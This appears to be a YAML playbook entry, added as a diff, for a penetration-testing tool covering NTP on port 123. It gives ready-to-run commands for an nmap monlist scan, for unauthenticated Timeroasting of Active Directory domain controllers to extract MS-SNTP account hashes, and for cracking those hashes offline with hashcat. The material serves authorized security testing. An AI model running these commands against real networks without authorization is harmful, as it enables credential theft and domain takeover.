@@ -1,0 +1,58 @@
+id: ntp
+title: Network Time Protocol & Timeroasting (Port 123)
+category: network
+description: Comprehensive enumeration and exploitation methodology for NTP and Windows Time Service (W32Time) on UDP port 123. Covers NTP monlist query, server info inspection, unauthenticated Timeroasting against Active Directory Domain Controllers, and offline MS-SNTP hash cracking.
+triggers:
+  ports:
+    - 123
+tags:
+  - ntp
+  - timeroasting
+  - timeroast
+  - active-directory
+  - w32time
+  - udp
+techniques:
+  - id: ntp-enum-info
+    title: NTP Service Info & Monlist Query
+    phase: reconnaissance
+    purpose: Inspect NTP server configuration, version information, peer associations, and test for NTP monlist reflection vulnerability.
+    commands:
+      - cmd: nmap -sU -p 123 --script ntp-info,ntp-monlist {{TARGET}}
+    expectedOutput:
+      - 123/udp open  ntp
+      - '| ntp-info:'
+      - '|_  version: ntpd 4.2.8 / Microsoft Windows Time Service'
+    commonMistakes:
+      - NTP runs exclusively over UDP; remember `-sU` flag in Nmap.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/pentesting-ntp
+  - id: ntp-timeroast-nxc
+    title: Timeroasting via NetExec (Extract MS-SNTP Digest Hashes)
+    phase: exploitation
+    purpose: Exploit Windows Time Service (W32Time) on the Domain Controller to request authenticated SNTP timestamps using account RIDs, extracting crackable MD5 authentication digests with zero initial credentials.
+    commands:
+      - cmd: nxc smb {{TARGET}} -u '' -p '' -M timeroast
+    expectedOutput:
+      - '[*] Querying DC for RID 500 (Administrator)...'
+      - $ntp$1$a839f...$93e7...
+      - '[+] Captured MS-SNTP hash for Administrator'
+    commonMistakes:
+      - If authenticated credentials are known, try `nxc smb {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast`.
+      - If NetExec timeroast module is unavailable, use `python3 timeroast.py --dc-ip {{TARGET}} -r 500-2000 -outputfile timeroast.hashes`.
+    references:
+      - https://github.com/Secarma/timeroast
+      - https://wadcoms.github.io/
+  - id: ntp-crack-timeroast
+    title: Crack Timeroast Hashes (Hashcat Mode 31300)
+    phase: exploitation
+    purpose: Crack the extracted MS-SNTP authentication digest hashes offline using Hashcat mode 31300 or John the Ripper.
+    commands:
+      - cmd: hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O
+    expectedOutput:
+      - $ntp$1$...:Password123!
+      - 'Status: Cracked'
+    commonMistakes:
+      - 'Ensure hash format matches Hashcat mode 31300 (format: `$ntp$1$<salt>$<hash>`).'
+    references:
+      - https://hashcat.net/wiki/doku.php?id=example_hashes
